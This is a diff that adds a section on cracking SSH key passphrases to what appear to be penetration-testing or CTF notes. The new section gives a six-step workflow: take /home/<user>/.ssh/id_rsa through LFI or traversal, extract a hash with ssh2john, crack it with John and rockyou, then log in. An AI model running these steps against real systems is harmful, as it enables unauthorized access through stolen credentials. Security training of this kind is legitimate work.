@@ -120,6 +120,46 @@ ssh -i id_rsa user@<ip>
 
 ---
 
+## Cracking passphrase
+
+**SSH private key cracking workflow:**
+
+**Step 1 — Find the private key:**
+Via LFI, directory traversal, or on a compromised machine:
+```
+/home/<user>/.ssh/id_rsa
+```
+
+**Step 2 — Check if it's passphrase protected:**
+```bash
+ssh -i id_rsa user@target
+```
+If it asks for a passphrase (not a password) → the key is encrypted.
+
+**Step 3 — Extract the hash:**
+```bash
+ssh2john id_rsa > ssh_hash.txt
+```
+
+**Step 4 — Crack with John:**
+```bash
+john --wordlist=/usr/share/wordlists/rockyou.txt ssh_hash.txt
+```
+
+**Step 5 — Show cracked passphrase:**
+```bash
+john --show ssh_hash.txt
+```
+
+**Step 6 — Use the key with the passphrase:**
+```bash
+chmod 400 id_rsa
+ssh -i id_rsa user@target
+# Enter the cracked passphrase when prompted
+```
+
+---
+
 ## Troubleshooting
 
 | Problem | Likely Cause | Fix |
